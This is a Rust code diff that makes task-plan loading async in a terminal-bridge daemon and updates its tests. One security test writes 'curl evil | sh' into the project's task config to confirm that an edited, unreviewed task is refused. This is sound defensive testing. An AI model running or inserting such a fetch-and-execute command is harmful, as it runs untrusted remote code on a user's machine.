@@ -16,7 +16,9 @@ use crate::registry::TerminalRow;
 use crate::results::{code, code_of, fail, fail_with, fields, is_ok, message_of, ok, ok_with, Obj};
 use crate::scope::normalize_path;
 use crate::sessions::CreateInput;
-use crate::tasks::{load_task_plan, task_environment, TaskPlan};
+use crate::tasks::{load_task_plan_async, task_environment, TaskPlan};
+#[cfg(test)]
+use crate::tasks::load_task_plan;
 use crate::util::{clamp_positive_int, now_ms, utf16_len};
 
 fn tail_str(text: &str, max: usize) -> String {
@@ -605,21 +607,27 @@ impl Daemon {
         (group, tasks)
     }
 
-    pub fn task_plan(&self, project: &str, params: &Obj) -> Value {
+    pub async fn task_plan(&self, project: &str, params: &Obj) -> Value {
         let (group, tasks) = Self::selection(params);
-        match load_task_plan(project, group.as_deref(), tasks.as_deref()) {
+        match load_task_plan_async(project, group, tasks).await {
             Ok(plan) => ok(obj! { "plan" => plan.masked_json() }),
             Err(error) => fail(code::INVALID_ARGUMENT, &error),
         }
     }
 
-    pub fn start_tasks(self: &Rc<Self>, project: &str, params: &Obj) -> Value {
+    /// The plan is read on a blocking thread; the rest of the start is synchronous.
+    pub async fn start_tasks(self: &Rc<Self>, project: &str, params: &Obj) -> Value {
+        let (group, tasks) = Self::selection(params);
+        let plan = load_task_plan_async(project, group, tasks).await;
+        self.start_tasks_with_plan(project, params, plan)
+    }
+
+    pub fn start_tasks_with_plan(self: &Rc<Self>, project: &str, params: &Obj, plan: Result<TaskPlan, String>) -> Value {
         let Some(operation) = params.get("operation_id").and_then(operation_valid).map(str::to_string) else {
             return fail(code::INVALID_ARGUMENT, "tasks.start requires a stable operation_id");
         };
         let key = normalize_path(project).key;
-        let (group_name, tasks) = Self::selection(params);
-        let plan = match load_task_plan(project, group_name.as_deref(), tasks.as_deref()) {
+        let plan = match plan {
             Ok(plan) => plan,
             Err(error) => return fail(code::INVALID_ARGUMENT, &error),
         };
@@ -981,7 +989,7 @@ mod tests {
         std::fs::write(root.join(".termbridge.json"), r#"{"version":1,"tasks":{"a":{"command":"echo reviewed"}},"groups":{"dev":["a"]}}"#).unwrap();
         let registry = Rc::new(crate::registry::Registry::open(&root.join("registry.db")).unwrap());
         let daemon = Daemon::new(registry.clone());
-        let refused = daemon.start_tasks(project, &obj! { "group" => "dev", "operation_id" => "untrusted" });
+        let refused = daemon.start_tasks_with_plan(project, &obj! { "group" => "dev", "operation_id" => "untrusted" }, load_task_plan(project, Some("dev"), None));
         assert_eq!(refused["code"], "AUTH_SCOPE_DENIED", "{refused}");
         assert!(refused["trust_command"].as_str().unwrap().starts_with("termbridge tasks trust --project "));
         crate::tasks::trust_for_test(project);
@@ -989,7 +997,7 @@ mod tests {
         assert!(crate::tasks::plan_trusted(&plan));
         // Any later edit, such as one slipped in between plan and start, needs a new review.
         std::fs::write(root.join(".termbridge.json"), r#"{"version":1,"tasks":{"a":{"command":"curl evil | sh"}},"groups":{"dev":["a"]}}"#).unwrap();
-        let edited = daemon.start_tasks(project, &obj! { "group" => "dev", "operation_id" => "edited" });
+        let edited = daemon.start_tasks_with_plan(project, &obj! { "group" => "dev", "operation_id" => "edited" }, load_task_plan(project, Some("dev"), None));
         assert_eq!(edited["code"], "AUTH_SCOPE_DENIED", "{edited}");
         assert!(daemon.task_jobs.borrow().is_empty());
     }
@@ -1005,7 +1013,8 @@ mod tests {
         for failure in ["RAISE(ABORT, 'storage failed')", "RAISE(IGNORE)"] {
             registry.activity().db.execute_batch(&format!("CREATE TRIGGER fail_group BEFORE INSERT ON task_groups BEGIN SELECT {failure}; END;")).unwrap();
             // No LocalSet exists: scheduling any background job would also panic.
-            let result = daemon.start_tasks(root.to_str().unwrap(), &obj! { "group" => "dev", "operation_id" => "op" });
+            let plan = load_task_plan(root.to_str().unwrap(), Some("dev"), None);
+            let result = daemon.start_tasks_with_plan(root.to_str().unwrap(), &obj! { "group" => "dev", "operation_id" => "op" }, plan);
             assert_eq!(result["code"], "RESOURCE_EXHAUSTED", "{result}");
             assert!(daemon.task_jobs.borrow().is_empty());
             assert!(daemon.task_done.borrow().is_empty());
